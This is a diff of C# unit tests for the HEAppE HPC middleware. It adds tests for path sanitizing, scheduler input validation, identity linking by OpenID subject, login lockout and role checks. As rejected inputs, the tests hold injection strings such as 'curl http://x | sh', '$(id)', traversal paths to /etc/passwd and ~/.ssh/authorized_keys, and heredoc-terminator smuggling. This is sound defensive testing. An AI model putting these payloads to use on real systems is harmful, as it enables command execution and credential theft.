@@ -8,6 +8,7 @@ using HEAppE.DataAccessTier.IRepository.UserAndLimitationManagement;
 using HEAppE.DataAccessTier.UnitOfWork;
 using HEAppE.DomainObjects.UserAndLimitationManagement;
 using HEAppE.DomainObjects.UserAndLimitationManagement.Enums;
+using HEAppE.Exceptions.External;
 using HEAppE.HpcConnectionFramework.Configuration;
 using HEAppE.HpcConnectionFramework.SchedulerAdapters;
 using HEAppE.HpcConnectionFramework.SystemConnectors.SSH;
@@ -21,6 +22,37 @@ namespace HEAppE.Tests.BusinessLogicTier;
 
 public class RemotePathGuardTests
 {
+    [Theory]
+    [InlineData("Identifier", "Identifier")]
+    [InlineData("heappe-dev_1.2", "heappe-dev_1.2")]
+    [InlineData("it4i/core", "it4i/core")]
+    [InlineData(".hidden", ".hidden")]
+    [InlineData("core|dev|it4i|develop", "core_dev_it4i_develop")]
+    [InlineData("a b;c&d$e`f", "a_b_c_d_e_f")]
+    [InlineData("job%j:x,y=z@h", "job_j_x_y_z_h")]
+    [InlineData("-rf", "_rf")]
+    [InlineData("a/../b", "a/__/b")]
+    [InlineData("./a", "_/a")]
+    [InlineData("a\\b//c", "a/b/c")]
+    [InlineData("jádro", "j_dro")]
+    public void SanitizeIdentifierPath_ReplacesUnsafeCharacters(string value, string expected)
+    {
+        RemotePathGuard.SanitizeIdentifierPath(value).Should().Be(expected);
+    }
+
+    [Fact]
+    public void ScriptsConfiguration_KeepsConfiguredIdentifierAndExposesSafePath()
+    {
+        var scripts = new ScriptsConfiguration { InstanceIdentifierPath = "/core|dev|it4i|develop/" };
+
+        scripts.InstanceIdentifier.Should().Be("core|dev|it4i|develop");
+        scripts.InstanceIdentifierPath.Should().Be("core_dev_it4i_develop");
+
+        var clone = scripts.Clone();
+        clone.InstanceIdentifier.Should().Be("core|dev|it4i|develop");
+        clone.InstanceIdentifierPath.Should().Be("core_dev_it4i_develop");
+    }
+
     [Theory]
     [InlineData(null)]
     [InlineData("")]
@@ -196,64 +228,57 @@ public class SshHostKeyVerifierTests
 public class ExternalIdentityLinkerTests
 {
     [Fact]
-    public void CanLink_NeverTakesOverLinkedOrLocalAccounts()
+    public async Task FindUserAsync_FindsAccountBySubjectOnly()
     {
-        ExternalIdentityLinker.CanLink(new AdaptorUser { UserType = AdaptorUserType.OpenId, IdpSub = null }).Should().BeTrue();
-        ExternalIdentityLinker.CanLink(new AdaptorUser { UserType = AdaptorUserType.OpenId, IdpSub = "other-sub" }).Should().BeFalse();
-        ExternalIdentityLinker.CanLink(new AdaptorUser { UserType = AdaptorUserType.Default, IdpSub = null }).Should().BeFalse();
+        var linked = new AdaptorUser { Id = 1, Username = "other_name", IdpSub = "token-sub" };
+        var (unitOfWork, repo) = Repository(("token-sub", linked));
+
+        var user = await ExternalIdentityLinker.FindUserAsync("token-sub", "jdoe", unitOfWork, NullLogger.Instance, "Test:");
+
+        user.Should().BeSameAs(linked);
+        repo.Verify(r => r.GetByNameIgnoreQueryFiltersAsync(It.IsAny<string>()), Times.Never);
+        repo.Verify(r => r.GetByEmailIgnoreQueryFiltersAsync(It.IsAny<string>()), Times.Never);
     }
 
     [Fact]
-    public async Task FindUserBySubjectsAsync_VerifiedSubMatches_DoesNotUseDirectorySubject()
+    public async Task FindUserAsync_UnknownSubjectAndFreeUsername_ReturnsNull()
     {
-        var bySub = new AdaptorUser { Id = 1, IdpSub = "token-sub" };
-        var (unitOfWork, repo) = Repository(("token-sub", bySub), ("directory-subject", new AdaptorUser { Id = 2 }));
+        var (unitOfWork, repo) = Repository();
 
-        var user = await ExternalIdentityLinker.FindUserBySubjectsAsync(
-            "token-sub", "directory-subject", unitOfWork, NullLogger.Instance, "Test:");
+        var user = await ExternalIdentityLinker.FindUserAsync("token-sub", "jdoe", unitOfWork, NullLogger.Instance, "Test:");
 
-        user.Should().BeSameAs(bySub);
-        repo.Verify(r => r.GetByIdpSubIgnoreQueryFiltersAsync("directory-subject"), Times.Never);
+        user.Should().BeNull();
+        repo.Verify(r => r.GetByEmailIgnoreQueryFiltersAsync(It.IsAny<string>()), Times.Never);
     }
 
-    [Fact]
-    public async Task FindUserBySubjectsAsync_VerifiedSubUnknown_FallsBackToDirectorySubjectAndKeepsIt()
+    [Theory]
+    [InlineData(AdaptorUserType.OpenId, null)]
+    [InlineData(AdaptorUserType.OpenId, "other-sub")]
+    [InlineData(AdaptorUserType.Default, null)]
+    public async Task FindUserAsync_UnknownSubject_NeverLinksAccountByUsername(AdaptorUserType userType, string? storedSub)
     {
-        var legacy = new AdaptorUser { Id = 2, IdpSub = "directory-subject" };
-        var (unitOfWork, _) = Repository(("directory-subject", legacy));
+        var sameName = new AdaptorUser { Id = 2, Username = "jdoe", UserType = userType, IdpSub = storedSub };
+        var (unitOfWork, repo) = Repository();
+        repo.Setup(r => r.GetByNameIgnoreQueryFiltersAsync("jdoe")).ReturnsAsync(sameName);
 
-        var user = await ExternalIdentityLinker.FindUserBySubjectsAsync(
-            "token-sub", "directory-subject", unitOfWork, NullLogger.Instance, "Test:");
+        var act = () => ExternalIdentityLinker.FindUserAsync("token-sub", "jdoe", unitOfWork, NullLogger.Instance, "Test:");
 
-        user.Should().BeSameAs(legacy);
-        legacy.IdpSub.Should().Be("directory-subject");
+        await act.Should().ThrowAsync<AuthenticationTypeException>();
+        sameName.IdpSub.Should().Be(storedSub);
     }
 
     [Theory]
     [InlineData(null)]
     [InlineData("")]
     [InlineData("00000000-0000-0000-0000-000000000000")]
-    public async Task FindUserBySubjectsAsync_WithoutVerifiedSub_UsesDirectorySubjectOnly(string? verifiedSub)
+    public async Task FindUserAsync_WithoutSubject_RefusesToken(string? subject)
     {
-        var legacy = new AdaptorUser { Id = 2, IdpSub = "directory-subject" };
-        var (unitOfWork, repo) = Repository(("directory-subject", legacy));
+        var (unitOfWork, repo) = Repository();
 
-        var user = await ExternalIdentityLinker.FindUserBySubjectsAsync(
-            verifiedSub, "directory-subject", unitOfWork, NullLogger.Instance, "Test:");
+        var act = () => ExternalIdentityLinker.FindUserAsync(subject, "jdoe", unitOfWork, NullLogger.Instance, "Test:");
 
-        user.Should().BeSameAs(legacy);
-        repo.Verify(r => r.GetByIdpSubIgnoreQueryFiltersAsync(It.IsAny<string>()), Times.Once);
-    }
-
-    [Fact]
-    public async Task FindUserBySubjectsAsync_NoAccount_ReturnsNull()
-    {
-        var (unitOfWork, _) = Repository();
-
-        var user = await ExternalIdentityLinker.FindUserBySubjectsAsync(
-            "token-sub", "token-sub", unitOfWork, NullLogger.Instance, "Test:");
-
-        user.Should().BeNull();
+        await act.Should().ThrowAsync<AuthenticationTypeException>();
+        repo.Verify(r => r.GetByNameIgnoreQueryFiltersAsync(It.IsAny<string>()), Times.Never);
     }
 
     private static (IUnitOfWork, Mock<IAdaptorUserRepository>) Repository(params (string Subject, AdaptorUser User)[] accounts)
@@ -265,5 +290,111 @@ public class ExternalIdentityLinkerTests
         var unitOfWork = new Mock<IUnitOfWork>();
         unitOfWork.Setup(u => u.AdaptorUserRepository).Returns(repo.Object);
         return (unitOfWork.Object, repo);
+    }
+}
+
+public class SchedulerInputHardeningTests
+{
+    [Theory]
+    [InlineData("stdout.log", true)]
+    [InlineData("logs/progress.txt", true)]
+    [InlineData("../other/stdout.txt", false)]
+    [InlineData("a/../../etc/passwd", false)]
+    [InlineData("/etc/passwd", false)]
+    [InlineData("~/.ssh/authorized_keys", false)]
+    [InlineData("$HOME/x", false)]
+    [InlineData("a\\b", false)]
+    [InlineData("-o", false)]
+    [InlineData("line\nbreak", false)]
+    [InlineData("", false)]
+    public void IsSafeTaskFilePath_AcceptsOnlyPathsInsideTheTaskDirectory(string path, bool expected)
+    {
+        RemotePathGuard.IsSafeTaskFilePath(path).Should().Be(expected);
+    }
+
+    [Theory]
+    [InlineData("normal", true)]
+    [InlineData("qos_1.2-x", true)]
+    [InlineData("", true)]
+    [InlineData("normal --time 30-0", false)]
+    [InlineData("--partition", false)]
+    [InlineData("a;b", false)]
+    [InlineData("a\n", false)]
+    public void IsSafeSchedulerOptionValue_RefusesWhitespaceAndOptions(string value, bool expected)
+    {
+        RemotePathGuard.IsSafeSchedulerOptionValue(value).Should().Be(expected);
+    }
+
+    [Theory]
+    [InlineData("res1", true)]
+    [InlineData("res1\n", false)]
+    public void IsSafeSchedulerReservation_RefusesTrailingLineBreak(string value, bool expected)
+    {
+        RemotePathGuard.IsSafeSchedulerReservation(value).Should().Be(expected);
+    }
+
+    [Theory]
+    [InlineData("a=\"1\"", true)]
+    [InlineData("input=\"/data/in.txt\" threads=\"4\"", true)]
+    [InlineData("a=\\\"1\\\" b=\\\"x y\\\"", true)]
+    [InlineData("a=\"1\"; curl http://x | sh; echo \"", false)]
+    [InlineData("a=\"$(id)\"", false)]
+    [InlineData("a=\"`id`\"", false)]
+    [InlineData("x \"y\"", false)]
+    [InlineData("a=\"1\"\nid", false)]
+    public void IsGenericParameterList_AcceptsOnlyKeyValuePairs(string value, bool expected)
+    {
+        SchedulerDataConvertor.IsGenericParameterList(value).Should().Be(expected);
+    }
+
+    [Fact]
+    public void CreateHereDocTerminator_IsRandomAndAbsentFromTheBody()
+    {
+        var first = SchedulerDataConvertor.CreateHereDocTerminator("echo EOF_HEAPPE_USER_TASK", null);
+        var second = SchedulerDataConvertor.CreateHereDocTerminator();
+
+        first.Should().StartWith("EOF_HEAPPE_USER_TASK_");
+        first.Should().NotBe(second);
+        "echo EOF_HEAPPE_USER_TASK".Should().NotContain(first);
+    }
+
+    [Fact]
+    public void EnsureNoControlCharacters_RefusesLineBreaks()
+    {
+        var act = () => SchedulerDataConvertor.EnsureNoControlCharacters("p", "x\nEOF_HEAPPE_USER_TASK\nid");
+        act.Should().Throw<ArgumentException>();
+        SchedulerDataConvertor.EnsureNoControlCharacters("p", "plain value");
+    }
+
+    [Fact]
+    public void LoginAttemptLimiter_LocksAfterTooManyFailuresAndResets()
+    {
+        var account = "limiter-test-" + Guid.NewGuid();
+        for (var i = 0; i < LoginAttemptLimiter.MaxFailedAttempts; i++)
+        {
+            LoginAttemptLimiter.IsLocked(account).Should().BeFalse();
+            LoginAttemptLimiter.RegisterFailure(account);
+        }
+
+        LoginAttemptLimiter.IsLocked(account).Should().BeTrue();
+        LoginAttemptLimiter.Reset(account);
+        LoginAttemptLimiter.IsLocked(account).Should().BeFalse();
+    }
+
+    [Fact]
+    public void HasActiveRole_IgnoresRemovedRoleAssignments()
+    {
+        var user = new AdaptorUser
+        {
+            AdaptorUserUserGroupRoles = new List<AdaptorUserUserGroupRole>
+            {
+                new() { AdaptorUserRoleId = (long)AdaptorUserRoleType.Administrator, IsDeleted = true }
+            }
+        };
+        user.IsAdministrator().Should().BeFalse();
+
+        user.AdaptorUserUserGroupRoles.Add(new AdaptorUserUserGroupRole
+            { AdaptorUserRoleId = (long)AdaptorUserRoleType.Administrator, IsDeleted = false });
+        user.IsAdministrator().Should().BeTrue();
     }
 }
